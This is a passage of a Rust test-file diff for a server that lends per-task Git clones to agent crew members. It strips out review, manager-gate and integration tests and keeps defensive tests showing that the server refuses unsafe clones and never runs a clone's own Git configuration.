     let unsafe_path = Some("unsafe_path");
     assert_eq!(w.place.prepare(&t1).err().map(|r| r.code), unsafe_path);
     assert_eq!(w.place.status(&t1).err().map(|r| r.code), unsafe_path);
-    assert_eq!(w.place.check(&t1).err().map(|r| r.code), unsafe_path);
-    assert_eq!(w.place.review(&t1).err().map(|r| r.code), unsafe_path);
-    assert_eq!(
-        w.place.integrate(&t1, Some(&check)).err().map(|r| r.code),
-        unsafe_path
-    );
     assert_eq!(w.place.remove(&t1).err().map(|r| r.code), unsafe_path);
-    assert!(copy.join("x.txt").exists(), "the copy is kept");
-    assert!(!marker.exists(), "the copy's own config ran in the server");
-}
-
-/// F65 G1 through every route of the slice that touches a copy: each answers 422 `unsafe_path` for a copy
-/// whose `.git` the CLI pointed elsewhere, and nothing of the copy runs.
-#[tokio::test]
-async fn every_route_over_a_copy_whose_git_points_elsewhere_refuses_and_runs_nothing() {
-    let rig = Rig::new("g1-routes");
-    let owner = || Some(access(true, false));
-    let (st, _) = rig.call(Method::POST, "/t1/prepare", owner()).await;
-    assert_eq!(st, StatusCode::CREATED);
-    let copy = copy_made_before(&rig.world, &rig.world.target("t1"));
-    commit(&copy, "x.txt", "x\n", "Work");
-    let marker = rig.world.dir.join("FILTER_RAN");
-    arm_gitdir(&copy, &marker);
-    for (method, uri) in [
-        (Method::GET, "/t1"),
-        (Method::POST, "/t1/prepare"),
-        (Method::GET, "/t1/review"),
-        (Method::POST, "/t1/check"),
-        (Method::POST, "/t1/integrate"),
-        (Method::DELETE, "/t1"),
-    ] {
-        let (st, body) = rig.call(method.clone(), uri, owner()).await;
-        assert_eq!(
-            (st, body["code"].as_str()),
-            (StatusCode::UNPROCESSABLE_ENTITY, Some("unsafe_path")),
-            "{method} {uri}"
-        );
-    }
     assert!(copy.join("x.txt").exists(), "the copy is kept");
     assert!(!marker.exists(), "the copy's own config ran in the server");
 }
@@ -2218,17 +1581,12 @@ fn the_status_names_every_changed_file_whole() {
     assert_eq!(names, ["README.md", "notes.txt"]);
 }
 
-/// The reviewer's turn never gets the author's copy: open_copy for a turn named `review` is Forbidden
-/// before anything is read, and a turn named anything else than `work` or `review` is no valid input.
+/// open_copy lends to a turn named `work` only: any other name is no valid input, before anything is read.
 #[test]
-fn a_reviewers_turn_never_gets_the_copy() {
+fn only_a_turn_named_work_gets_the_copy() {
     let mira = app_platform::documents::crew_principal("mira", "Mira");
     let open = |input: Value| super::super::operations::open(&mira, "open_copy", input).err();
-    assert_eq!(
-        open(json!({ "taskId": "t1", "taskTurn": "review" })),
-        Some(OperationError::Forbidden)
-    );
-    for bad in [json!("Review"), json!(""), json!(1), json!(null)] {
+    for bad in [json!("review"), json!(""), json!(1), json!(null)] {
         assert_eq!(
             open(json!({ "taskId": "t1", "taskTurn": bad })),
             Some(OperationError::Invalid("invalid_input"))
@@ -2304,9 +1662,9 @@ fn the_copies_live_only_in_the_folder_the_host_grants() {
     assert_eq!(production_place().unwrap().root(), dir.path());
 }
 
-// ── F91: gates of a development task ─────────────────────────────────────────────────────────
+// ── F91: a task and its turn ─────────────────────────────────────────────────────────────────
 
-/// A board with development task t1 (assigned to mira, with criteria) and ordinary task t2.
+/// A board with task t1 (assigned to mira, with criteria) and task t2.
 fn board() -> Value {
     json!({ "items": [
         { "id": "t1", "ownerIds": ["mira"], "acceptanceCriteria": "Tests pass",
@@ -2315,40 +1673,8 @@ fn board() -> Value {
     ] })
 }
 
-/// A crew: mira runs on this machine under lead; remote runs elsewhere with no manager; the captain is a person.
-fn crew() -> Value {
-    json!({
-        "members": [
-            { "id": "mira", "kind": "agent", "subscriptionId": "s-local", "managerId": "lead" },
-            { "id": "lead", "kind": "agent", "subscriptionId": "s-local" },
-            { "id": "remote", "kind": "agent", "subscriptionId": "s-far" },
-            { "id": "captain", "kind": "human" }
-        ],
-        "subscriptions": [
-            { "id": "s-local", "enabled": true, "machineId": "local" },
-            { "id": "s-far", "enabled": true, "machineId": "a".repeat(64) }
-        ]
-    })
-}
-
 fn ready_turn() -> Turn {
-    Turn {
-        board: board(),
-        crew: crew(),
-        excluded: Default::default(),
-    }
-}
-
-fn gate(
-    board: &Value,
-    crew: &Value,
-    excluded: &[&str],
-    task: &str,
-    who: &[&str],
-) -> Result<(), &'static str> {
-    let excluded = excluded.iter().map(|s| s.to_string()).collect();
-    let who: Vec<String> = who.iter().map(|s| s.to_string()).collect();
-    gates::turn(board, crew, &excluded, task, &who)
+    Turn { board: board() }
 }
 
 fn entry(target: &Target) -> Entry {
@@ -2356,13 +1682,7 @@ fn entry(target: &Target) -> Entry {
         branch: target.branch(),
         target: target.clone(),
         prepared_at: 1,
-        check: None,
         integrated: None,
-        merged: None,
-        rule: None,
-        checks: None,
-        executors: None,
-        round: 0,
         sent: None,
         removed_at: None,
         removed_why: None,
@@ -2370,99 +1690,26 @@ fn entry(target: &Target) -> Entry {
     }
 }
 
+/// The owner's decision (23 Dec): readiness criteria are no condition of a turn.
 #[test]
-fn a_development_turn_needs_criteria_and_a_manager_actually_assigned() {
-    assert_eq!(gate(&board(), &crew(), &[], "t1", &["mira"]), Ok(()));
-    let mut vague = board();
-    vague["items"][0]["acceptanceCriteria"] = json!("  ");
-    assert_eq!(
-        gate(&vague, &crew(), &[], "t1", &["mira"]),
-        Err("no_criteria")
-    );
-    vague["items"][0]
-        .as_object_mut()
-        .unwrap()
-        .remove("acceptanceCriteria");
-    assert_eq!(
-        gate(&vague, &crew(), &[], "t1", &["mira"]),
-        Err("no_criteria")
-    );
-
-    let mut c = crew();
-    c["members"][0].as_object_mut().unwrap().remove("managerId");
-    assert_eq!(gate(&board(), &c, &[], "t1", &["mira"]), Err("no_manager"));
-    c["members"][0]["managerId"] = json!("");
-    assert_eq!(gate(&board(), &c, &[], "t1", &["mira"]), Err("no_manager"));
-    c["members"][0]["managerId"] = json!("ghost");
-    assert_eq!(
-        gate(&board(), &c, &[], "t1", &["mira"]),
-        Err("manager_unknown")
-    );
-    assert_eq!(
-        gate(&board(), &crew(), &["lead"], "t1", &["mira"]),
-        Err("manager_excluded")
-    );
-    // An executor the crew does not know, or a crew that cannot be read: the gate fails closed.
-    assert_eq!(
-        gate(&board(), &crew(), &[], "t1", &["stranger"]),
-        Err("no_manager")
-    );
-    assert_eq!(
-        gate(&board(), &Value::Null, &[], "t1", &["mira"]),
-        Err("no_manager")
-    );
-    assert_eq!(
-        gate(&board(), &crew(), &[], "t9", &["mira"]),
-        Err("no_task")
-    );
-}
-
-#[test]
-fn no_manager_is_needed_for_an_ordinary_task_or_away_from_this_machine() {
-    let mut c = crew();
-    c["members"][0].as_object_mut().unwrap().remove("managerId");
-    // An ordinary task (no repository) goes as before: no criteria, no manager.
-    assert_eq!(gate(&board(), &c, &[], "t2", &["mira"]), Ok(()));
-    // A turn on another machine, or a person, is not a local executor.
-    assert_eq!(
-        gate(&board(), &c, &[], "t1", &["remote", "captain"]),
-        Ok(())
-    );
-}
-
-#[test]
-fn path_of_refuses_a_turn_that_fails_the_gate_and_names_why() {
-    let w = World::new("path-gates");
+fn a_turn_needs_no_criteria() {
+    let w = World::new("no-gates");
     let t1 = w.target("t1");
     w.place.prepare(&t1).unwrap();
     let mut data = Copies::default();
     data.copies.insert("t1".into(), entry(&t1));
     let mira = app_platform::documents::crew_principal("mira", "Mira");
     let mut turn = ready_turn();
+    let task = turn.board["items"][0].as_object_mut().unwrap();
+    task.remove("acceptanceCriteria");
     assert_eq!(
         path_answer(&w.place, &data, "t1", &mira, &turn)["outcome"],
         "ready"
     );
-    turn.excluded.insert("lead".into());
-    assert_eq!(
-        path_answer(&w.place, &data, "t1", &mira, &turn),
-        json!({ "outcome": "refused", "reason": "manager_excluded" })
-    );
-    // The owner asks for the assignees' turn: the same gate.
-    let owner = Principal {
-        id: "captain".into(),
-        name: "Captain".into(),
-        email: String::new(),
-        owner: true,
-    };
-    assert_eq!(
-        path_answer(&w.place, &data, "t1", &owner, &turn)["reason"],
-        "manager_excluded"
-    );
 }
 
 #[test]
-fn head_names_the_commit_of_the_task_branch_and_whether_a_check_saw_it() {
+fn head_names_the_commit_of_the_task_branch() {
     let w = World::new("head");
     let t1 = w.target("t1");
     let (copy, _) = w.place.prepare(&t1).unwrap();
@@ -2473,17 +1720,7 @@ fn head_names_the_commit_of_the_task_branch_and_whether_a_check_saw_it() {
     let mira = app_platform::documents::crew_principal("mira", "Mira");
     assert_eq!(
         head_answer(&w.place, &data, "t1", &mira, &board()),
-        json!({ "outcome": "ready", "commit": head, "checked": false })
-    );
-    let mut checked = entry(&t1);
-    checked.check = Some(Checked {
-        check: w.place.check(&t1).unwrap(),
-        at: 2,
-    });
-    data.copies.insert("t1".into(), checked);
-    assert_eq!(
-        head_answer(&w.place, &data, "t1", &mira, &board())["checked"],
-        true
+        json!({ "outcome": "ready", "commit": head })
     );
     let lev = app_platform::documents::crew_principal("lev", "Lev");
     assert_eq!(
@@ -2492,255 +1729,9 @@ fn head_names_the_commit_of_the_task_branch_and_whether_a_check_saw_it() {
     );
 }
 
-#[tokio::test]
-async fn integrate_needs_a_valid_review_of_the_checked_head_and_a_manual_mark_is_no_review() {
-    let rig = Rig::new("review-gate");
-    let owner = || Some(access(true, false));
-    let (st, _) = rig.call(Method::POST, "/t1/prepare", owner()).await;
-    assert_eq!(st, StatusCode::CREATED);
-    let copy = rig.world.place.root().join("copies/t1");
-    commit(&copy, "x.txt", "x\n", "Work");
-    hand_in(&rig.world, &rig.world.target("t1"));
-    let (_, body) = rig.call(Method::POST, "/t1/check", owner()).await;
-    let head = body["check"]["head"].as_str().unwrap().to_owned();
-    // No review; one not approved (also after the owner accepted the task by hand with a mark); one
-    // gone stale; assignments not answering.
-    for outcome in ["none", "not_approved", "stale", "unavailable"] {
-        *rig.review.lock().unwrap() = json!({ "outcome": outcome });
-        let (st, body) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-        assert_eq!(
-            (st, body["code"].as_str()),
-            (StatusCode::CONFLICT, Some("review_required")),
-            "{outcome}"
-        );
-        // Liza: the refusal names why in one code, as copy_has_work names its files.
-        assert_eq!(body["reason"], outcome, "{body}");
-    }
-    // The sub-reason of review_unverified is the code; what is not a code is never echoed.
-    for (answer, reason) in [
-        (
-            json!({ "outcome": "review_unverified", "reason": "binary_files" }),
-            "binary_files",
-        ),
-        (
-            json!({ "outcome": "review_unverified" }),
-            "review_unverified",
-        ),
-        (
-            json!({ "outcome": "review_unverified", "reason": "<b>Bad</b>" }),
-            "review_unverified",
-        ),
-        (
-            json!({ "outcome": "model_unconfirmed" }),
-            "model_unconfirmed",
-        ),
-        (json!({ "outcome": "Not A Code!" }), "unavailable"),
-        (json!({}), "unavailable"),
-    ] {
-        *rig.review.lock().unwrap() = answer.clone();
-        let (st, body) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-        assert_eq!(
-            (st, body["code"].as_str(), body["reason"].as_str()),
-            (StatusCode::CONFLICT, Some("review_required"), Some(reason)),
-            "{answer}"
-        );
-        assert!(!body["error"].as_str().unwrap().contains('<'), "{body}");
-    }
-    // A valid review of another commit, or of none.
-    for commit in [json!("0".repeat(40)), Value::Null] {
-        *rig.review.lock().unwrap() =
-            json!({ "outcome": "valid", "reviewerId": "r", "commit": commit });
-        let (st, body) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-        assert_eq!(
-            (st, body["code"].as_str()),
-            (StatusCode::CONFLICT, Some("review_stale"))
-        );
-    }
-    // A newly taken head makes the verdict on the earlier one stale: integrate needs one of exactly
-    // the head taken now (and checked).
-    *rig.review.lock().unwrap() = json!({ "outcome": "valid", "reviewerId": "r", "commit": head });
-    commit(&copy, "y.txt", "y\n", "More work");
-    let newer = hand_in(&rig.world, &rig.world.target("t1"));
-    let (_, body) = rig.call(Method::POST, "/t1/check", owner()).await;
-    assert_eq!(body["check"]["head"], newer.as_str());
-    let (st, body) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-    assert_eq!(
-        (st, body["code"].as_str()),
-        (StatusCode::CONFLICT, Some("review_stale")),
-        "the verdict on {head} passed for {newer}"
-    );
-    *rig.review.lock().unwrap() = json!({ "outcome": "valid", "reviewerId": "r", "commit": newer });
-    let (st, body) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-    assert_eq!(st, StatusCode::OK, "{body}");
-}
-
-/// Liza (F65, the ring of slices): integrate builds the packet of the head itself and gives review_state
-/// what it is (`{outcome, commit, mergeBase, packetSha256}`, never its text); assignments does not call
-/// back. A head whose packet is not built is refused review_required with that reason, even on an answer
-/// of valid.
-#[tokio::test]
-async fn integrate_gives_review_state_the_packet_of_the_head() {
-    let rig = Rig::new("review-packet-given");
-    let owner = || Some(access(true, false));
-    let (st, _) = rig.call(Method::POST, "/t1/prepare", owner()).await;
-    assert_eq!(st, StatusCode::CREATED);
-    let copy = rig.world.place.root().join("copies/t1");
-    commit(&copy, "x.txt", "x\n", "Work");
-    let head = hand_in(&rig.world, &rig.world.target("t1"));
-    let (_, body) = rig.call(Method::POST, "/t1/check", owner()).await;
-    assert_eq!(body["check"]["head"], head.as_str());
-    let packet = rig
-        .world
-        .place
-        .review_packet(&rig.world.target("t1"), Some(&head))
-        .unwrap();
-    *rig.review.lock().unwrap() = json!({ "outcome": "valid", "reviewerId": "r", "commit": head });
-    let (st, body) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-    assert_eq!(st, StatusCode::OK, "{body}");
-    assert_eq!(
-        *rig.asked.lock().unwrap(),
-        json!({
-            "taskId": "t1",
-            "head": head,
-            "packet": {
-                "outcome": "built",
-                "commit": head,
-                "mergeBase": packet.merge_base,
-                "packetSha256": packet.sha256,
-            },
-        })
-    );
-
-    let rig = Rig::new("review-packet-binary");
-    let (st, _) = rig.call(Method::POST, "/t1/prepare", owner()).await;
-    assert_eq!(st, StatusCode::CREATED);
-    let copy = rig.world.place.root().join("copies/t1");
-    std::fs::write(copy.join("logo.bin"), [0u8, 159, 146, 150, 0, 1, 2]).unwrap();
-    sh(&copy, &["add", "-A"]);
-    sh(&copy, &["commit", "-q", "-m", "Logo"]);
-    let head = hand_in(&rig.world, &rig.world.target("t1"));
-    let (_, body) = rig.call(Method::POST, "/t1/check", owner()).await;
-    assert_eq!(body["check"]["passed"], true, "{body}");
-    *rig.review.lock().unwrap() = json!({ "outcome": "valid", "reviewerId": "r", "commit": head });
-    let (st, body) = rig.call(Method::POST, "/t1/integrate", owner()).await;
-    assert_eq!(
-        (st, body["code"].as_str(), body["reason"].as_str()),
-        (
-            StatusCode::CONFLICT,
-            Some("review_required"),
-            Some("binary_files")
-        ),
-        "{body}"
-    );
-    assert_eq!(
-        *rig.asked.lock().unwrap(),
-        json!({ "taskId": "t1", "head": head, "packet": { "outcome": "binary_files" } })
-    );
-}
-
-/// W1 (F65): review_state is asked under STEP_LOCK, which may have been waited for behind another step for
-/// minutes: the answer is of this moment. Withdrawn meanwhile, nothing is merged; still valid, the merge goes
-/// at the first try, however long the wait was.
-#[tokio::test]
-async fn review_state_is_asked_after_the_wait_for_the_lock() {
-    for withdrawn in [true, false] {
-        let rig = Rig::new(&format!("review-after-wait-{withdrawn}"));
-        let owner = || Some(access(true, false));
-        let (st, _) = rig.call(Method::POST, "/t1/prepare", owner()).await;
-        assert_eq!(st, StatusCode::CREATED);
-        let copy = rig.world.place.root().join("copies/t1");
-        commit(&copy, "x.txt", "x\n", "Work");
-        let head = hand_in(&rig.world, &rig.world.target("t1"));
-        rig.call(Method::POST, "/t1/check", owner()).await;
-        *rig.review.lock().unwrap() =
-            json!({ "outcome": "valid", "reviewerId": "r", "commit": head });
-        let base = rig.world.mirror_ref("refs/heads/main");
-        let held = rig.world.place.step_lock().unwrap();
-        let ((st, body), ()) =
-            tokio::join!(rig.call(Method::POST, "/t1/integrate", owner()), async {
-                tokio::time::sleep(std::time::Duration::from_millis(1500)).await;
-                if withdrawn {
-                    *rig.review.lock().unwrap() = json!({ "outcome": "not_approved" });
-                }
-                drop(held);
-            });
-        if withdrawn {
-            assert_eq!(
-                (st, body["code"].as_str()),
-                (StatusCode::CONFLICT, Some("review_required")),
-                "{body}"
-            );
-            assert_eq!(rig.world.mirror_ref("refs/heads/main"), base);
-        } else {
-            assert_eq!(st, StatusCode::OK, "{body}");
-        }
-    }
-}
-
-#[test]
-fn a_development_turn_without_an_executor_is_held_to_the_gate() {
-    // fork-f73 review (1): no assignees, the owner asks: the gate must not pass by default.
-    assert_eq!(gate(&board(), &crew(), &[], "t1", &[]), Err("no_manager"));
-    let w = World::new("path-nobody");
-    let t1 = w.target("t1");
-    w.place.prepare(&t1).unwrap();
-    let mut data = Copies::default();
-    data.copies.insert("t1".into(), entry(&t1));
-    let owner = Principal {
-        id: "captain".into(),
-        name: "Captain".into(),
-        email: String::new(),
-        owner: true,
-    };
-    let mut turn = ready_turn();
-    turn.board["items"][0]["ownerIds"] = json!([]);
-    assert_eq!(
-        path_answer(&w.place, &data, "t1", &owner, &turn),
-        json!({ "outcome": "refused", "reason": "no_manager" })
-    );
-    // An ordinary task without assignees still has no stages.
-    let mut ordinary = board();
-    ordinary["items"][1]["ownerIds"] = json!([]);
-    assert_eq!(gate(&ordinary, &crew(), &[], "t2", &[]), Ok(()));
-}
-
-#[test]
-fn only_a_known_remote_subscription_skips_the_manager_gate() {
-    // fork-f73 review (2): no subscription, or one the crew does not list, counts as local.
-    let mut c = crew();
-    c["members"][2]
-        .as_object_mut()
-        .unwrap()
-        .remove("subscriptionId");
-    assert_eq!(
-        gate(&board(), &c, &[], "t1", &["remote"]),
-        Err("no_manager")
-    );
-    c["members"][2]["subscriptionId"] = json!("s-gone");
-    assert_eq!(
-        gate(&board(), &c, &[], "t1", &["remote"]),
-        Err("no_manager")
-    );
-    // A known subscription without a machine is not known to be remote either.
-    let mut c = crew();
-    c["subscriptions"][1]
-        .as_object_mut()
-        .unwrap()
-        .remove("machineId");
-    assert_eq!(
-        gate(&board(), &c, &[], "t1", &["remote"]),
-        Err("no_manager")
-    );
-    // A known remote one skips it; a person is no executor.
-    assert_eq!(
-        gate(&board(), &crew(), &[], "t1", &["remote", "captain"]),
-        Ok(())
-    );
-}
-
-/// F91: a task that names no repository has no copy, and its turn runs as before (`none`). Only who may
-/// ask hears it; an unknown task or an unreadable board stops the turn; a task with a repository goes on
-/// to its copy.
+/// F91: a task without code, or one that names a repository of a department (an earlier version's), has no
+/// copy, and its turn runs as before (`none`). Only who may ask hears it; an unknown task or an unreadable
+/// board stops the turn; a task with code goes on to its copy.
 #[test]
 fn a_task_without_a_repository_lets_its_turn_run_as_before() {
     let owner = Principal {
@@ -2755,11 +1746,17 @@ fn a_task_without_a_repository_lets_its_turn_run_as_before() {
     let copy = || json!({ "outcome": "ready", "path": "/copy" });
     let board = json!({ "items": [
         { "id": "t1", "ownerIds": ["mira"] },
-        { "id": "t2", "ownerIds": ["mira"],
-          "repository": { "departmentId": "dept-1", "repositoryId": "repo-1" } }
+        { "id": "t2", "ownerIds": ["mira"], "code": true,
+          "repository": { "departmentId": "dept-1", "repositoryId": "repo-1" } },
+        { "id": "t3", "ownerIds": ["mira"], "code": true }
     ] });
     let repository = |task: &str| {
-        target::binding(&board, task)
+        let ship = target::Ship {
+            url: "https://example.test/team/ship.git".into(),
+            branch: "main".into(),
+            entry: "e1".into(),
+        };
+        target::choose(&board, task, Some(ship))
             .map(drop)
             .map_err(|refusal| refusal.code)
     };
@@ -2768,7 +1765,11 @@ fn a_task_without_a_repository_lets_its_turn_run_as_before() {
             turn_answer(repository("t1"), who, &owners, copy),
             json!({ "outcome": "none" })
         );
-        assert_eq!(turn_answer(repository("t2"), who, &owners, copy), copy());
+        assert_eq!(
+            turn_answer(repository("t2"), who, &owners, copy),
+            json!({ "outcome": "none" })
+        );
+        assert_eq!(turn_answer(repository("t3"), who, &owners, copy), copy());
         assert_eq!(
             turn_answer(repository("t9"), who, &owners, copy)["reason"],
             "no_task"
@@ -2847,8 +1848,8 @@ fn a_prepared_copy_is_a_clone_of_its_own_with_no_way_to_the_mirror() {
 
 /// B (b): once the clone is the agent's, the server never runs Git over it. The clone's own config names
 /// a filter that only touches a marker and marks every file for it (plain Git in the clone runs it); then
-/// every step of the server — taking a bundle, status, check, review, head, path_of, open_copy, integrate
-/// and remove — runs, and the marker is never made. Remove deletes the clone without Git.
+/// every step of the server — taking a bundle, status, sending the branch, head, path_of, open_copy and
+/// remove — runs, and the marker is never made. Remove deletes the clone without Git.
 #[test]
 fn the_server_never_runs_git_over_the_agents_clone() {
     let w = World::new("b-no-git");
@@ -2877,9 +1878,8 @@ fn the_server_never_runs_git_over_the_agents_clone() {
 
     assert_eq!(w.place.accept(&t1, bundle, &head).unwrap(), head);
     assert_eq!(w.place.status(&t1).unwrap().head, head);
-    let check = w.place.check(&t1).unwrap();
-    assert!(check.passed, "the taken commit does not pass the check");
-    assert_eq!(w.place.review(&t1).unwrap().commits.len(), 1);
+    w.place.push_task(&t1);
+    assert_eq!(sh(&w.remote, &["rev-parse", "task-t1"]), head);
     assert_eq!(
         head_answer(&w.place, &data, "t1", &mira, &board())["commit"],
         head.as_str()
@@ -2891,7 +1891,6 @@ fn the_server_never_runs_git_over_the_agents_clone() {
     let lent = lend_answer(&w.place, &data, "t1", &mira, &ready_turn()).unwrap();
     assert_eq!(lent.path(), copy.as_path());
     drop(lent);
-    w.place.integrate(&t1, Some(&check)).unwrap();
     // The change after the commit keeps the clone (read as data, no Git, nothing normalised: what the
     // clone's filter made of the files is not what they hold). Put back to the commit's bytes, read from
     // the mirror for every file of its tree (`add -A` may have run the filter over any of them, so not only
@@ -3108,7 +2107,7 @@ impl Desk {
         head
     }
 
-    /// The owner's removal, as the route makes it: the record and the place in one step.
+    /// The removal of the copy: the record and the place.
     fn remove(&self, now: u64) -> Result<(), &'static str> {
         let mut data = load(&self.store).ok().unwrap();
         let removed = remove_entry(&self.w.place, &mut data, "t1", now).map_err(|e| e.code)?;
@@ -3176,9 +2175,7 @@ fn the_executors_work_turn_hands_in_its_bundle_and_a_repeat_moves_nothing() {
     assert_eq!(d.w.mirror_ref("refs/heads/task-t1"), head);
     assert!(!d.w.place.root().join("quarantine/t1").exists());
 
-    // Taken and integrated, the copy still waits for the lane: only its end of the turn lets it go.
-    let check = d.w.place.check(&d.t).unwrap();
-    d.w.place.integrate(&d.t, Some(&check)).unwrap();
+    // Taken and in the repository, the copy still waits for the lane: only its end of the turn lets it go.
     assert_eq!(d.remove(9), Err("turn_running"));
     assert_eq!(
         end_turn_in(&d.store, &d.w.place, &mira, "t1", Some(&a)).unwrap()["outcome"],
@@ -3202,7 +2199,7 @@ fn a_hand_in_sends_the_tasks_branch_to_the_repository() {
     assert_eq!(d.w.remote_main(), base);
 }
 
-/// Only the executor's work turn hands in: the reviewer's turn, a turn not named, and anyone the task is
+/// Only the executor's work turn hands in: a turn not named work, and anyone the task is
 /// not assigned to are refused, and the mirror does not move.
 #[test]
 fn only_the_executors_work_turn_hands_in() {
@@ -3211,7 +2208,10 @@ fn only_the_executors_work_turn_hands_in() {
     let head = d.bundle_work(&mira, "a.txt");
     let before = d.w.mirror_ref("refs/heads/task-t1");
     let review = json!({ "taskId": "t1", "taskTurn": "review", "commit": head });
-    assert_eq!(d.accept(&mira, review), Err(OperationError::Forbidden));
+    assert_eq!(
+        d.accept(&mira, review),
+        Err(OperationError::Invalid("invalid_input"))
+    );
     let unnamed = json!({ "taskId": "t1", "commit": head });
     assert_eq!(
         d.accept(&mira, unnamed),
@@ -3253,20 +2253,6 @@ fn a_changed_base_or_assignment_refuses_the_hand_in() {
     );
     assert_eq!(answer, Err(OperationError::Invalid("repository_changed")));
 
-    let mut unmanaged = ready_turn();
-    unmanaged.crew["members"][0]
-        .as_object_mut()
-        .unwrap()
-        .remove("managerId");
-    let answer = accept_work_in(
-        &d.store,
-        &d.w.place,
-        &d.given(),
-        &unmanaged,
-        &mira,
-        &work_turn(&head),
-    );
-    assert_eq!(answer, Err(OperationError::Invalid("no_manager")));
     assert_eq!(d.w.mirror_ref("refs/heads/task-t1"), before);
 }
 
@@ -3429,30 +2415,6 @@ fn a_copy_takes_no_more_marks_than_it_may_hold() {
     );
 }
 
-/// The owner's removal through HTTP is held to the same mark.
-#[tokio::test]
-async fn the_owner_cannot_remove_a_copy_while_its_turn_runs() {
-    let rig = Rig::new("turn-mark-http");
-    let owner = || Some(access(true, false));
-    let (st, body) = rig.call(Method::POST, "/t1/prepare", owner()).await;
-    assert_eq!(st, StatusCode::CREATED, "{body}");
-    let store = Store::new(rig.world.dir.join("data"), DEFAULT_QUOTA_BYTES)
-        .for_slice(SLICE_ID)
-        .unwrap();
-    let mut data = load(&store).ok().unwrap();
-    data.copies.get_mut("t1").unwrap().turns = vec![TurnMark {
-        started_at: 1,
-        by: "mira".into(),
-        boot: boot().to_owned(),
-        token: "a".repeat(32),
-    }];
-    assert!(save(&store, &mut data).is_ok());
-    let (st, body) = rig.call(Method::DELETE, "/t1", owner()).await;
-    assert_eq!(st, StatusCode::CONFLICT, "{body}");
-    assert_eq!(body["code"], "turn_running");
-    assert!(rig.world.place.root().join("copies/t1").exists());
-}
-
 /// A1: a bundle naming the task's branch twice is no bundle of one commit.
 #[test]
 fn a_bundle_naming_the_branch_twice_is_refused() {
@@ -3506,14 +2468,7 @@ fn only_packs_move_into_the_mirror_and_a_bundle_needs_room() {
     assert!(!room_for_bundle(u64::MAX, u64::MAX));
 }
 
-// ---- R1/R5: the review packet, built by the server from the mirror alone ---------------------
-
-/// The board with t1's review given to `reviewer` in `status`.
-fn board_reviewed(reviewer: &str, status: &str) -> Value {
-    let mut board = board();
-    board["items"][0]["review"] = json!({ "reviewerId": reviewer, "status": status });
-    board
-}
+// ---- The owner ---------------------------------------------------------------------------
 
 fn owner() -> Principal {
     Principal {
@@ -3522,353 +2477,6 @@ fn owner() -> Principal {
         email: "owner@example.test".into(),
         owner: true,
     }
-}
-
-/// R5 (Liza): the packet is the owner's, or the task's reviewer's while the review is assigned or under
-/// way, a member of the crew now, an agent, not excluded. Nobody else; one rule, in one place.
-#[test]
-fn only_the_owner_and_the_tasks_reviewer_may_read_its_packet() {
-    let crew = crew();
-    let none = std::collections::BTreeSet::new();
-    let lead = app_platform::documents::crew_principal("lead", "Lead");
-    let may = |board: &Value, excluded: &std::collections::BTreeSet<String>, who: &Principal| {
-        gates::may_read_packet(board, &crew, excluded, "t1", who)
-    };
-    let reviewing = board_reviewed("lead", "reviewing");
-    assert!(may(&reviewing, &none, &owner()));
-    assert!(may(&reviewing, &none, &lead));
-    assert!(may(&board_reviewed("lead", "assigned"), &none, &lead));
-    // A stranger, the executor, a reviewer replaced, a review closed, an excluded or unknown reviewer, a
-    // person, a task with no review.
-    let remote = app_platform::documents::crew_principal("remote", "Remote");
-    let mira = app_platform::documents::crew_principal("mira", "Mira");
-    assert!(!may(&reviewing, &none, &remote));
-    assert!(!may(&reviewing, &none, &mira));
-    assert!(!may(&board_reviewed("remote", "reviewing"), &none, &lead));
-    assert!(!may(&board_reviewed("lead", "approved"), &none, &lead));
-    let excluded: std::collections::BTreeSet<String> = ["lead".to_owned()].into();
-    assert!(!may(&reviewing, &excluded, &lead));
-    let ghost = app_platform::documents::crew_principal("ghost", "Ghost");
-    assert!(!may(&board_reviewed("ghost", "reviewing"), &none, &ghost));
-    let captain = app_platform::documents::crew_principal("captain", "Captain");
-    assert!(!may(
-        &board_reviewed("captain", "reviewing"),
-        &none,
-        &captain
-    ));
-    assert!(!may(&board(), &none, &lead));
-    assert!(!may(&reviewing, &none, &owner_of_nothing()));
-    assert!(
-        may(&board(), &none, &owner()),
-        "the owner reads any task's packet"
-    );
-}
-
-fn owner_of_nothing() -> Principal {
-    Principal {
-        id: "someone".into(),
-        name: "Someone".into(),
-        email: String::new(),
-        owner: false,
-    }
-}
-
-/// A world with t1 prepared and one commit of work taken from the clone: the mirror's head of the task.
-fn worked(name: &str, file: &str, text: &str) -> (World, Target, String) {
-    let w = World::new(name);
-    let t = w.target("t1");
-    w.place.prepare(&t).unwrap();
-    let copy = w.place.root().join("copies/t1");
-    commit(&copy, file, text, "Work on the task");
-    let head = hand_in(&w, &t);
-    (w, t, head)
-}
-
-/// R1: the packet is the log and the diff from the merge base to exactly the task's head, built on the
-/// mirror; the same commit gives the same packet (and sha) again, and the clone is never read: with it
-/// gone the packet is the same. A commit that is not the task's head has none.
-#[test]
-fn the_review_packet_is_the_heads_log_and_diff_built_on_the_mirror() {
-    let (w, t, head) = worked("packet", "feature.txt", "a feature\n");
-    let packet = w.place.review_packet(&t, Some(&head)).unwrap();
-    assert_eq!(packet.commit, head);
-    // F65 P2: the packet is from the merge base with the base, and names it.
-    let base = sh(&w.other, &["rev-parse", "HEAD"]);
-    assert_eq!(packet.merge_base, base);
-    assert!(packet.text.contains(&format!("merge base: {base}\n")));
-    assert!(packet.text.contains(&head), "{}", packet.text);
-    assert!(packet.text.contains("Work on the task"));
-    assert!(packet.text.contains("+++ b/feature.txt"));
-    assert!(packet.text.contains("+a feature"));
-    let sha = format!("{:x}", Sha256::digest(packet.text.as_bytes()));
-    assert_eq!(packet.sha256, sha);
-    assert_eq!(
-        w.place.review_packet(&t, Some(&head)).unwrap().sha256,
-        sha,
-        "not deterministic"
-    );
-    // Liza (1, A): with no commit named, the packet is of the task's head on the mirror.
-    let of_head = w.place.review_packet(&t, None).unwrap();
-    assert_eq!(
-        (of_head.commit.as_str(), of_head.sha256.as_str()),
-        (head.as_str(), sha.as_str())
-    );
-    std::fs::remove_dir_all(w.place.root().join("copies/t1")).unwrap();
-    assert_eq!(
-        w.place.review_packet(&t, Some(&head)).unwrap().sha256,
-        sha,
-        "the clone was read"
-    );
-    for wrong in [
-        base.as_str(),
-        "0".repeat(40).as_str(),
